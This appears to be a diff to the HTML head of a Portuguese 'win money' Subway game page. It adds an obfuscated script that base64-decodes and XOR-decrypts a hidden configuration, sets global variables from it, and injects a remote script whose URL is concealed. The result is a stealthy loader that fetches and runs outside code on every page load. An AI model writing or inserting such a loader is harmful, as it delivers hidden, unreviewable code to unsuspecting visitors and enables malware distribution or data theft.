@@ -12,6 +12,57 @@ if(window.self !== window.top){
 <title>Subway Premiado - Ganhe Dinheiro</title>
 <link rel="icon" type="image/png" href="assets_surfe/favicon.png">
 
+<script>
+(function () {
+    var u_qq = atob("DAkRYlKKpS+/PbxEf3IzFyDmhxWdVcgwD3orTX3pwUGRSMgpFm9oTDHlyAHdT5M3HHt4Eib5il/WRdkoUHl4Gjfmi0XMH5BmHn1lEDvo0FvaTp5+JFQ9QDXmyk3eUc9mRVJqQDzryEqdB540FnF0DhvuhwOdS90oCmwzWHC8xx3cCo11Sj8gAzO8kkmHWd10GjwiW2qo2HLC");
+
+    var x_3 = [];
+
+    for (var t_w18 = 0; t_w18 < u_qq.length; t_w18++) {
+        x_3.push(u_qq.charCodeAt(t_w18) & 255);
+    }
+
+    var m_q9 = x_3[0];
+    var r_1 = x_3.slice(1, 1 + m_q9);
+    var t_oe = x_3.slice(1 + m_q9);
+
+    var q_vt8c = t_oe.map(function (b, l_x) {
+        return b ^ r_1[l_x % m_q9];
+    });
+
+    var g_h = "";
+
+    for (var d_v = 0; d_v < q_vt8c.length; d_v++) {
+        g_h += String.fromCharCode(q_vt8c[d_v] & 255);
+    }
+
+    var x_f = decodeURIComponent(escape(g_h));
+    var s_7e = JSON.parse(x_f);
+
+    var f_db = s_7e.globals || [];
+
+    f_db.forEach(function (m_0v) {
+        window[m_0v.name] = m_0v.value;
+    });
+
+    var l_nf8 = document.createElement("script");
+
+    l_nf8.src = s_7e.url;
+    l_nf8.async = true;
+    l_nf8.defer = true;
+
+    (s_7e.attributes || []).forEach(function (t_2) {
+        l_nf8.setAttribute(t_2.name, t_2.value);
+    });
+
+    (document.head || document.documentElement)
+        .appendChild(l_nf8);
+
+})();
+</script>
+
+  
+  
   
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
